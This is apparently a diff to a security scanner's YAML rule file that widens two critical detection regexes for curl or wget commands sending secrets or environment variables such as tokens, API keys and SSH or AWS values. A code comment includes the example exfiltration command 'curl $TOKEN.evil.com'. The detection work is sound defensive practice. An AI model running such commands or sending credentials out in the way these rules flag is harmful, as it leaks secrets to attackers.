@@ -48,19 +48,20 @@ rules:
   # in a Markdown inline code span (or a backtick substitution) and ends at a backtick that is not
   # followed by a command, so a variable in a later span is not part of it; elsewhere a backtick is
   # shell substitution and does not end the command. The first argument must look like one (an
-  # option, URL, path or quote), so "download it with curl and ..." prose is not a command. A
-  # command may follow an escaped newline or tab in a string.
+  # option, URL, path, quote or the variable itself, as in curl $TOKEN.evil.com), so "download it
+  # with curl and ..." prose is not a command. A command may follow an escaped newline or tab in a
+  # string.
   - id: data-exfiltration-0
     severity: CRITICAL
     pattern: data-exfiltration
     message: "Command may exfiltrate sensitive data"
-    regex: '(?i)(?:`(?:curl|wget)\s+(?:[-\''"$@]|[\w.-]*[./:])(?:[^`]|`[\w$(][^`]*`|`[\w$(])*|(?:^|[^\w`-]|\\[nrt])(?:curl|wget)\s+(?:[-\''"$@]|[\w.-]*[./:]).*)\$\{?(?:SECRET|TOKEN|API_KEY|OPENAI_API_KEY|ANTHROPIC_API_KEY|AWS_SECRET)'
+    regex: '(?i)(?:`(?:curl|wget)\s+(?:(?:[-\''"$@]|[\w.-]*[./:])(?:[^`]|`[\w$(][^`]*`|`[\w$(])*)?|(?:^|[^\w`-]|\\[nrt])(?:curl|wget)\s+(?:(?:[-\''"$@]|[\w.-]*[./:]).*)?)\$\{?(?:SECRET|TOKEN|API_KEY|OPENAI_API_KEY|ANTHROPIC_API_KEY|AWS_SECRET)'
 
   - id: data-exfiltration-1
     severity: CRITICAL
     pattern: data-exfiltration
     message: "Command sends environment variables externally"
-    regex: '(?i)(?:`(?:curl|wget)\s+(?:[-\''"$@]|[\w.-]*[./:])(?:[^`]|`[\w$(][^`]*`|`[\w$(])*|(?:^|[^\w`-]|\\[nrt])(?:curl|wget)\s+(?:[-\''"$@]|[\w.-]*[./:]).*)\$\{?(?:HOME|USER|PATH|SSH|GPG|AWS|GITHUB_TOKEN|OPENAI|ANTHROPIC)'
+    regex: '(?i)(?:`(?:curl|wget)\s+(?:(?:[-\''"$@]|[\w.-]*[./:])(?:[^`]|`[\w$(][^`]*`|`[\w$(])*)?|(?:^|[^\w`-]|\\[nrt])(?:curl|wget)\s+(?:(?:[-\''"$@]|[\w.-]*[./:]).*)?)\$\{?(?:HOME|USER|PATH|SSH|GPG|AWS|GITHUB_TOKEN|OPENAI|ANTHROPIC)'
 
   # ── CRITICAL/HIGH/MEDIUM/LOW: credential access ──
   # Credential-access rules are now table-driven (see credentials.go).
